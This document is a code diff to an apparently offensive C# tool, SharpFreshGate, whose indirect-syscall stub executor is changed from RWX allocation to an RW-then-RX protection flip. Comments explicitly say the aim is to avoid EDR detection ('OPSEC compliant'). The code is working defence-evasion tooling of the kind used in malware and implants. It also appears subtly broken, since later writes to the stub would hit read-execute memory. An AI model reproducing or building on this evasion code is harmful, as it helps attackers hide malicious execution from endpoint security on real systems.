@@ -29,6 +29,7 @@ namespace SharpFreshGate.Core
         private static IntPtr _stubMemory = IntPtr.Zero;
         private static SyscallDelegate _syscallExecutor = null;
         private static bool _initialized = false;
+        private static bool _stubExecutable = false;
 
         private const int STUB_SIZE = 128;
 
@@ -42,12 +43,12 @@ namespace SharpFreshGate.Core
 
             Logger.Info("Initializing indirect syscall executor...");
 
-            // Allocate executable memory for our stub
+            // OPSEC: Allocate as RW first (not RWX to avoid EDR detection)
             _stubMemory = DynamicInvoke.VirtualAlloc(
                 IntPtr.Zero,
                 (UIntPtr)STUB_SIZE,
                 NativeConstants.MEM_COMMIT | NativeConstants.MEM_RESERVE,
-                NativeConstants.PAGE_EXECUTE_READWRITE);
+                NativeConstants.PAGE_READWRITE);
 
             if (_stubMemory == IntPtr.Zero)
             {
@@ -115,6 +116,27 @@ namespace SharpFreshGate.Core
 
             // Write stub to memory
             Marshal.Copy(stub, 0, _stubMemory, stub.Length);
+
+            // OPSEC: Change protection from RW to RX (only on first write)
+            if (!_stubExecutable)
+            {
+                uint oldProtect;
+                bool result = DynamicInvoke.VirtualProtect(
+                    _stubMemory,
+                    (UIntPtr)STUB_SIZE,
+                    NativeConstants.PAGE_EXECUTE_READ,
+                    out oldProtect);
+
+                if (!result)
+                {
+                    Logger.Warning($"Failed to change stub memory to RX: {Marshal.GetLastWin32Error()}");
+                }
+                else
+                {
+                    Logger.Info("Stub memory protection changed to Execute-Read (OPSEC compliant)");
+                    _stubExecutable = true;
+                }
+            }
         }
 
         /// <summary>
